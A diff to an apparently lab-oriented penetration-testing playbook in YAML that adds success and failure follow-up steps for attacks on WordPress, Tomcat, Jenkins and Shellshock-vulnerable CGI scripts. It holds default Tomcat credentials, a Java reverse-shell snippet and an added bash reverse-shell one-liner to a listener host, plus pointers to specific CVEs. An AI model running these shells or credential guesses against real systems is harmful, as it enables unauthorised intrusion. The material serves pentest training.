@@ -31,6 +31,8 @@ techniques:
       - '[+] Users: admin, editor, webmaster'
     commonMistakes:
       - Not using `--plugins-detection aggressive` if passive mode misses custom plugins.
+    ifSuccess: Vulnerable plugin found! Search Exploit-DB for public Metasploit/Python exploit.
+    ifFailure: No vulnerable plugins. Try password bruteforce on `xmlrpc.php` or `wp-login.php`.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/wordpress
   - id: apps-tomcat-war-upload
@@ -44,6 +46,8 @@ techniques:
       - '[Kali Listener: Connection received from {{TARGET}}]'
     commonMistakes:
       - 'Test default Tomcat credentials: `tomcat:s3cret`, `admin:admin`, `tomcat:tomcat`, `admin:password`.'
+    ifSuccess: Java reverse shell spawned on Kali listener! Stabilize shell.
+    ifFailure: Manager access denied (403/401). Check AJP port 8009 (Ghostcat CVE-2020-1938).
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/tomcat
   - id: apps-jenkins-groovy-rce
@@ -58,6 +62,8 @@ techniques:
       - root
     commonMistakes:
       - 'To spawn a reverse shell, execute: `String host="{{LHOST|10.10.14.2}}";int port=4444;Process p=new ProcessBuilder("/bin/bash","-i").redirectErrorStream(true).start();...`.'
+    ifSuccess: Command executed! Spawn interactive reverse shell.
+    ifFailure: Script console restricted. Check for unauthenticated CLI / CVE-2024-23897.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/jenkins
   - id: apps-shellshock-cgi
@@ -70,5 +76,7 @@ techniques:
       - uid=33(www-data) gid=33(www-data) groups=33(www-data)
     commonMistakes:
       - Ensure target endpoint is an executable `.cgi` or `.sh` script inside `/cgi-bin/`.
+    ifSuccess: 'Shellshock RCE confirmed! Trigger reverse shell: `/bin/bash -i >& /dev/tcp/{{LHOST|10.10.14.2}}/4444 0>&1`.'
+    ifFailure: CGI script not vulnerable or bash patched. Check other web endpoints.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/cgi
